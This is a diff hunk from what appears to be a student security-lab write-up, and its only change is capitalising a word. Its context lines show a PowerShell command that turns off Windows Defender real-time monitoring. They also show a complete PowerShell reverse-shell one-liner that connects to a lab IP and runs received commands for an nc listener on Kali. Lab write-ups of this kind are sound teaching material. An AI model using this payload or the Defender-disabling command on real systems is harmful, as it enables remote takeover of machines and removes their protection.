@@ -21,7 +21,7 @@ I would then test this further by using the Weevely webshell I made in [Lab 8.1 
 Then I logged onto my Windows VM and turned off Windows Defender with the following command in Powershell:
 * ```Set-MpPreference -DisableRealtimeMonitoring $true```
 
-Afterwards, with a ```nc``` listener (same command as above) on my Kali VM, I could run the following code in Command Prompt on my Windows VM to have a powershell reverse shell in Kali (example of this in screenshot):
+Afterwards, with a ```nc``` listener (same command as above) on my Kali VM, I could run the following code in Command Prompt on my Windows VM to have a Powershell reverse shell in Kali (example of this in screenshot):
 * ```powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.103',4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"```  
 
 ![D3](https://user-images.githubusercontent.com/71083461/199618533-4570894c-d206-4ef7-acee-268aee7092cc.PNG)  
